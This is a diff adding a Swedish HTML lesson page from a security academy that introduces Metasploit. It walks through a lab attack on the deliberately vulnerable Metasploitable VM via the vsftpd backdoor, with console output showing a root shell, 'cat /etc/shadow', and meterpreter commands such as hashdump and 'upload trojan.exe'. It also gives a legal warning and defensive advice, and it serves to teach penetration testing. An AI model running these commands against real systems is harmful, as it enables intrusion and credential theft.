@@ -1,0 +1,334 @@
+<!DOCTYPE html>
+<html lang="sv">
+<head>
+<link rel="icon" type="image/svg+xml" href="/favicon.svg">
+<link rel="apple-touch-icon" href="/favicon.svg">
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Lektion 17 | Vad är Metasploit? | Säkerkoll Akademi</title>
+<meta name="description" content="Metasploit är det stora exploit-frameworket. 2000+ moduler, exploits för nästan varje publicerad sårbarhet. Lär dig grunden: msfconsole, exploit, payload och listener.">
+
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Fraunces:ital,opsz,wght@0,9..144,300;0,9..144,400;0,9..144,500;0,9..144,600;0,9..144,700;1,9..144,400;1,9..144,500&family=Geist:wght@300;400;500;600;700&family=Geist+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/akademi/assets/lesson.css">
+
+<style>
+.term { background: #0e1419; color: #d6d6d6; padding: 22px 26px; font-family: var(--mono); font-size: 0.9rem; line-height: 1.55; border-radius: 2px; margin: 22px 0; overflow-x: auto; border-left: 3px solid var(--accent); position: relative; }
+.term::before { content: 'mrrobot$'; position: absolute; top: 10px; right: 16px; font-size: 0.62rem; letter-spacing: 0.16em; color: rgba(214, 214, 214, 0.35); }
+.term .prompt { color: var(--accent); user-select: none; }
+.term .prompt::before { content: '$ '; }
+.term .comment { color: #6b7a8f; font-style: italic; }
+.term .out { color: #a8b0bc; }
+.term .ok { color: #6fb37f; }
+.term .danger { color: #d68b6e; }
+.term .blue { color: #8ab4d8; }
+.term pre { font-family: inherit; font-size: inherit; line-height: inherit; margin: 0; white-space: pre-wrap; }
+.warn-strong { background: rgba(214, 139, 110, 0.08); border: 1.5px solid #d68b6e; padding: 18px 22px; margin: 24px 0; border-radius: 2px; font-size: 0.96rem; color: var(--ink); position: relative; }
+.warn-strong::before { content: 'varning'; position: absolute; top: -10px; left: 22px; background: var(--bg); font-family: var(--mono); font-size: 0.66rem; letter-spacing: 0.18em; text-transform: uppercase; color: #b85b3a; padding: 0 10px; }
+.try-this { background: rgba(199, 106, 74, 0.06); border: 1.5px solid var(--accent); padding: 24px 28px; margin: 28px 0; border-radius: 2px; position: relative; }
+.try-this::before { content: 'prova själv'; position: absolute; top: -10px; left: 22px; background: var(--bg); font-family: var(--mono); font-size: 0.66rem; letter-spacing: 0.18em; text-transform: uppercase; color: var(--accent-deep); padding: 0 10px; }
+.try-this h3 { font-family: var(--serif); font-style: italic; font-size: 1.2rem; color: var(--ink); margin-top: 0; margin-bottom: 10px; }
+.try-this p { font-size: 0.96rem; color: var(--ink-soft); margin-bottom: 12px; }
+.try-this code { font-family: var(--mono); font-size: 0.88em; background: var(--bg-alt); padding: 2px 6px; border-radius: 2px; }
+.locked-cta { margin-top: 60px; padding: 38px 36px; background: var(--bg-deep); border-top: 2px solid var(--ink); text-align: center; }
+.locked-cta h3 { font-size: 1.7rem; font-style: italic; margin-bottom: 12px; }
+.locked-cta p { color: var(--ink-soft); max-width: 50ch; margin: 0 auto 22px; }
+
+.concept-row {
+  display: grid;
+  grid-template-columns: repeat(3, 1fr);
+  gap: 14px;
+  margin: 24px 0;
+}
+.concept {
+  background: var(--paper);
+  border: 1px solid var(--line-strong);
+  padding: 20px;
+}
+.concept .label {
+  font-family: var(--mono); font-size: 0.7rem;
+  letter-spacing: 0.14em; text-transform: uppercase;
+  color: var(--accent-deep); margin-bottom: 6px;
+}
+.concept h4 {
+  font-family: var(--serif); font-style: italic;
+  font-size: 1.2rem; margin-bottom: 6px;
+}
+.concept p { font-size: 0.92rem; color: var(--ink-soft); line-height: 1.5; }
+@media (max-width: 720px) { .concept-row { grid-template-columns: 1fr; } }
+</style>
+  <link rel="stylesheet" href="/assets/nav.css">
+<link rel="stylesheet" href="/assets/theme.css">
+<link rel="stylesheet" href="/assets/ny.css">
+<script>try{var d=document.documentElement,l=localStorage,t=l.getItem('sk-theme');if(t==='dark'||(t==='system'&&matchMedia('(prefers-color-scheme: dark)').matches))d.setAttribute('data-theme','dark');var a=l.getItem('sk-accent');if(a)d.setAttribute('data-accent',a);var z=l.getItem('sk-text');if(z)d.setAttribute('data-text',z);if(l.getItem('sk-motion')==='reduce')d.setAttribute('data-motion','reduce')}catch(e){}</script>
+</head>
+<body>
+
+<div class="guides"></div>
+
+<nav class="top">
+  <div class="nav-inner">
+    <a href="/" class="logo">
+      <span class="logo-mark"></span>
+      <span>Säkerkoll</span>
+    </a>
+    <button class="nav-toggle" id="nav-toggle" aria-label="Meny" aria-expanded="false">
+      <span></span><span></span><span></span>
+    </button>
+    <div class="nav-links" id="nav-links">
+      <a href="/akademi">Akademi</a>
+      <a href="/community">Community</a>
+      <a href="/konvertera">Konvertera</a>
+      <a href="/#pro">Pro</a>
+      <div class="nav-dd" id="nav-dd">
+        <button type="button" class="nav-dd-btn" id="nav-dd-btn" aria-expanded="false" aria-haspopup="true">Verktyg <span class="dd-caret" aria-hidden="true">▾</span></button>
+        <div class="nav-dd-menu" id="nav-dd-menu">
+          <a href="/generator">Lösenordsgenerator</a>
+          <a href="/krypterad-lapp">Krypterad lapp</a>
+          <a href="/url-koll">URL-koll</a>
+          <a href="/quiz">Säkerhetsquiz</a>
+        </div>
+      </div>
+      <a href="/om">Om oss</a>
+      <a class="nav-login" id="nav-login" href="/akademi/logga-in">Logga in</a>
+    </div>
+  </div>
+</nav>
+
+<div class="account-strip" id="account-strip">
+  <div class="inner">
+    <div class="left">
+      <span class="dot"></span>
+      <span id="acc-label">akademin körs anonymt, inget sparas</span>
+      <span class="progress" id="acc-progress"></span>
+    </div>
+    <div><a id="acc-action" href="/akademi/logga-in">skapa kontonummer →</a></div>
+  </div>
+</div>
+
+<section class="crumb">
+  <div class="container-narrow">
+    <div class="crumb-row">
+      <a href="/akademi">Akademin</a>
+      <span class="sep">/</span>
+      <span class="here">Lektion 17, Metasploit</span>
+    </div>
+  </div>
+</section>
+
+<section class="lesson-hero">
+  <div class="container-narrow">
+    <span class="eyebrow">lektion 17 · exploit</span>
+    <h1 style="margin-top:18px;">Vad är <em>Metasploit?</em></h1>
+    <p class="sub">Det största open-source-frameworket för penetrationstestning. 2000+ exploits, 1000+ post-exploit-moduler. Om en sårbarhet är offentlig sedan 2003 så finns den oftast i Metasploit.</p>
+  </div>
+</section>
+
+<article class="lesson-body track-pane on">
+  <div class="container-narrow">
+
+    <p class="lead">Metasploit är inte ett enskilt verktyg, det är ett ramverk. Det är som "Lego för exploits". Du väljer en sårbarhet (exploit), en nyttolast som ska köras om exploiten lyckas (payload), och en lyssnare som tar emot kopplingen tillbaka, sen kör du.</p>
+
+    <div class="warn-strong">
+      <strong>Bara för utbildning.</strong> Metasploit är ett aktivt angreppsverktyg. Att köra det mot ett system du inte äger eller har skriftligt tillstånd att testa är dataintrång enligt svensk lag, punkt slut. Lagliga övningsmål: <strong>Metasploitable 2/3</strong> (en avsiktligt sårbar VM från Rapid7, gjord för exakt detta), HackTheBox, TryHackMe, eller VirtualBox-VM:ar du själv satt upp.
+    </div>
+
+    <h2><span class="section-num">01</span>Vad Metasploit egentligen är</h2>
+    <p>Tre saker bygger upp en attack i Metasploit:</p>
+
+    <div class="concept-row">
+      <div class="concept">
+        <div class="label">01</div>
+        <h4>Exploit</h4>
+        <p>Koden som utnyttjar en specifik bugg i ett specifikt system. T.ex. "MS17-010 EternalBlue" mot Windows 7 med SMB-port öppen.</p>
+      </div>
+      <div class="concept">
+        <div class="label">02</div>
+        <h4>Payload</h4>
+        <p>Vad som händer <em>efter</em> exploiten lyckas. T.ex. en reverse shell, en meterpreter-session, eller "lägg till en användare".</p>
+      </div>
+      <div class="concept">
+        <div class="label">03</div>
+        <h4>Listener</h4>
+        <p>Din sida. Ofta en port på din maskin som väntar på att payloaden ska "ringa hem" så du får kopplingen.</p>
+      </div>
+    </div>
+
+    <p>Ovanpå det finns hundratals <strong>auxiliary-moduler</strong> (skannrar, fuzzers, brute-forcers) och <strong>post-moduler</strong> (kör efter en lyckad exploit: dumpa lösenord, ladda upp filer, persistera).</p>
+
+    <h2><span class="section-num">02</span>Installation</h2>
+    <p>Lättast: använd Kali Linux. Det har Metasploit förinstallerat.</p>
+
+    <div class="term">
+      <pre><span class="comment"># Linux (Ubuntu/Debian)</span>
+<span class="prompt"></span>curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb &gt; msfinstall &amp;&amp; chmod 755 msfinstall &amp;&amp; ./msfinstall
+
+<span class="comment"># macOS / Windows: ladda ner installer från</span>
+<span class="comment"># metasploit.com/download</span></pre>
+    </div>
+
+    <h2><span class="section-num">03</span>Starta msfconsole</h2>
+
+    <div class="term">
+      <pre><span class="prompt"></span>msfconsole
+
+<span class="out">       =[ metasploit v6.3.45-dev                          ]
++ -- --=[ 2378 exploits - 1239 auxiliary - 415 post       ]
++ -- --=[ 1390 payloads - 47 encoders - 11 nops           ]
++ -- --=[ 9 evasion                                       ]
+Metasploit tip: Use sessions -i &lt;id&gt; to interact with a session</span>
+
+<span class="blue">msf6 &gt;</span></pre>
+    </div>
+
+    <p>Du är nu inne i Metasploit-konsolen. Allt nedan körs där.</p>
+
+    <h2><span class="section-num">04</span>Hela attack-flödet (mot Metasploitable)</h2>
+
+    <p>Metasploitable är en VM som Rapid7 gjort. Den har medvetet hål överallt och är skapad <em>för att övas på</em>. Sätt upp den i VirtualBox enligt instruktioner på <code>sourceforge.net/projects/metasploitable</code>.</p>
+
+    <div class="term">
+      <pre><span class="comment"># 1. Sök efter en exploit (vsftpd-bakdörren som lades in 2011)</span>
+<span class="blue">msf6 &gt;</span> search vsftpd
+
+<span class="out">   #  Name                                  Disclosure Date  Rank       Description
+   -  ----                                  ---------------  ----       -----------
+   0  exploit/unix/ftp/vsftpd_234_backdoor  2011-07-03       excellent  VSFTPD v2.3.4 Backdoor Command Execution</span>
+
+<span class="comment"># 2. Använd den exploiten</span>
+<span class="blue">msf6 &gt;</span> use exploit/unix/ftp/vsftpd_234_backdoor
+
+<span class="comment"># 3. Se vilka options som behöver sättas</span>
+<span class="blue">msf6 exploit(vsftpd_234_backdoor) &gt;</span> options
+
+<span class="out">Name    Current Setting  Required  Description
+----    ---------------  --------  -----------
+RHOSTS                   yes       The target host(s)
+RPORT   21               yes       The target port (TCP)</span>
+
+<span class="comment"># 4. Sätt målets IP (din Metasploitable-VM)</span>
+<span class="blue">msf6 exploit(vsftpd_234_backdoor) &gt;</span> set RHOSTS 192.168.56.101
+
+<span class="comment"># 5. Kör attacken</span>
+<span class="blue">msf6 exploit(vsftpd_234_backdoor) &gt;</span> exploit
+
+<span class="out">[*] 192.168.56.101:21 - Banner: 220 (vsFTPd 2.3.4)
+[*] 192.168.56.101:21 - USER: 331 Please specify the password.
+[+] 192.168.56.101:21 - Backdoor service has been spawned, handler...</span>
+<span class="ok">[+] 192.168.56.101:21 - UID: uid=0(root) gid=0(root)
+[*] Found shell.
+[*] Command shell session 1 opened (192.168.56.10:42345 -&gt; 192.168.56.101:6200)</span>
+
+<span class="comment"># 6. Du är inne — som root</span>
+<span class="prompt"></span>whoami
+<span class="ok">root</span>
+<span class="prompt"></span>cat /etc/shadow</pre>
+    </div>
+
+    <p>Det är hela cykeln: search → use → set options → exploit → session öppnad. Logiken är samma för i princip alla 2000+ exploits.</p>
+
+    <h2><span class="section-num">05</span>Meterpreter</h2>
+    <p>Den vanligaste payloaden i Metasploit är <strong>meterpreter</strong>: en fullfjädrad fjärrstyrnings-payload som inte rör hårddisken (lever bara i minnet) och har 100+ inbyggda kommandon.</p>
+    <div class="term">
+      <pre><span class="comment"># inne i en meterpreter-session</span>
+<span class="blue">meterpreter &gt;</span> sysinfo
+<span class="blue">meterpreter &gt;</span> getuid
+<span class="blue">meterpreter &gt;</span> screenshot
+<span class="blue">meterpreter &gt;</span> hashdump        <span class="comment"># dumpa Windows-lösenordshashar</span>
+<span class="blue">meterpreter &gt;</span> download fil.txt
+<span class="blue">meterpreter &gt;</span> upload trojan.exe
+<span class="blue">meterpreter &gt;</span> shell            <span class="comment"># droppa till en cmd/sh-prompt</span></pre>
+    </div>
+
+    <h2><span class="section-num">06</span>Andra moduler du bör känna till</h2>
+    <ul>
+      <li><strong>auxiliary/scanner/portscan/tcp</strong>: Metasploits inbyggda portscanner</li>
+      <li><strong>auxiliary/scanner/smb/smb_login</strong>: brute force SMB-inloggningar</li>
+      <li><strong>post/multi/recon/local_exploit_suggester</strong>: föreslår nästa exploit givet en öppen session</li>
+      <li><strong>auxiliary/scanner/http/wordpress_login_enum</strong>: testa Wordpress-användarnamn</li>
+    </ul>
+
+    <h2><span class="section-num">07</span>Hur du skyddar dig</h2>
+    <ul>
+      <li><strong>Patcha snabbt.</strong> När en CVE släpps tar det timmar innan en Metasploit-modul finns. Det är ett vapenkapplöpning.</li>
+      <li><strong>Minska attack-ytan.</strong> Stäng portar du inte använder. Avinstallera tjänster du inte behöver.</li>
+      <li><strong>Segmentera nätverket.</strong> En sårbar VM ska inte stå på samma nätverk som din arbets-PC.</li>
+      <li><strong>EDR / antivirus.</strong> Moderna lösningar fångar meterpreter-payloader.</li>
+    </ul>
+
+    <h2><span class="section-num">08</span>Vad du lärt dig</h2>
+    <ul>
+      <li>Metasploit är ett ramverk: exploit + payload + listener = attack</li>
+      <li>Kommandoflöde: <code>search</code> → <code>use</code> → <code>set</code> → <code>exploit</code></li>
+      <li>Meterpreter är en kraftfull payload med 100+ inbyggda kommandon</li>
+      <li>Metasploitable är den lagliga övnings-VM:n att skjuta på</li>
+      <li>Försvar = patcha snabbt + minska attack-yta + segmentera nätverket</li>
+    </ul>
+
+    <div class="try-this">
+      <h3>Övning: din första exploit i ett labb</h3>
+      <p>1. Installera VirtualBox och ladda ner <strong>Metasploitable 2</strong> från SourceForge.</p>
+      <p>2. Starta VM:n. Ta reda på dess IP-adress (logga in med <code>msfadmin/msfadmin</code>, kör <code>ifconfig</code>).</p>
+      <p>3. På din hostmaskin: <code>msfconsole</code>.</p>
+      <p>4. Följ flödet ovan: <code>search vsftpd</code> → <code>use ...</code> → <code>set RHOSTS &lt;IP&gt;</code> → <code>exploit</code>.</p>
+      <p>5. När du är inne som root, kör <code>cat /etc/passwd</code> och <code>cat /etc/shadow</code>. Detta är hela "game over", full kontroll över systemet.</p>
+      <p>6. Bonus: prova fler exploits, Metasploitable har ~20 inbyggda hål. <code>search type:exploit</code> och bläddra.</p>
+    </div>
+
+  </div>
+</article>
+
+<section>
+  <div class="container-narrow">
+    <div class="locked-cta">
+      <h3>Bra jobbat, du har <em>klarat hela verktygsserien</em>.</h3>
+      <p>Du har nu sett basen i en pentesters verktygslåda: recon (Nmap, Nikto, Recon-ng, Maltego), exploit (sqlmap, Metasploit) och cracking (hashcat, John). Fortsätt öva i HackTheBox och TryHackMe, det är där färdigheterna sätter sig.</p>
+      <a class="btn" href="/akademi">
+        Tillbaka till akademin
+        <span class="arrow">→</span>
+      </a>
+    </div>
+  </div>
+</section>
+
+<footer class="fot">
+  <div class="wrap-fot">
+    <div class="fot-grid">
+      <div>
+        <a href="/" class="logo"><span class="logo-mark"></span>Säkerkoll</a>
+        <p>Säkerhetsverktyg för vanligt folk. Utan reklam, utan spårare, utan konton du inte bett om.</p>
+      </div>
+      <div><h4>Verktyg</h4><ul>
+        <li><a class="nav-link" href="/">Lösenordskoll</a></li>
+        <li><a class="nav-link" href="/konvertera">Konvertera filer</a></li>
+        <li><a class="nav-link" href="/krypterad-lapp">Krypterad lapp</a></li>
+        <li><a class="nav-link" href="/url-koll">URL-koll</a></li>
+      </ul></div>
+      <div><h4>Lär dig</h4><ul>
+        <li><a class="nav-link" href="/#lar-dig">Akademin</a></li>
+        <li><a class="nav-link" href="/community">Communityt</a></li>
+        <li><a class="nav-link" href="/quiz">Säkerhetsquiz</a></li>
+      </ul></div>
+      <div><h4>Säkerkoll</h4><ul>
+        <li><a class="nav-link" href="/#pro">Pro</a></li>
+        <li><a class="nav-link" href="/om">Om oss</a></li>
+        <li><a class="nav-link" href="/integritet">Integritet</a></li>
+      </ul></div>
+    </div>
+    <div class="fot-rad">
+      <span>Byggd i Sverige. Din data stannar hos dig.</span>
+      <span>Webb av <a class="nav-link" href="https://skribia.com">Skribia</a></span>
+    </div>
+  </div>
+</footer>
+
+<script src="/akademi/assets/auth.js"></script>
+<script src="/akademi/assets/lesson.js"></script>
+<script>
+SakerkollLesson.init({});
+</script>
+<script defer src="/assets/pro-nav.js"></script>
+<script defer src="/assets/ny.js"></script>
+</body>
+</html>
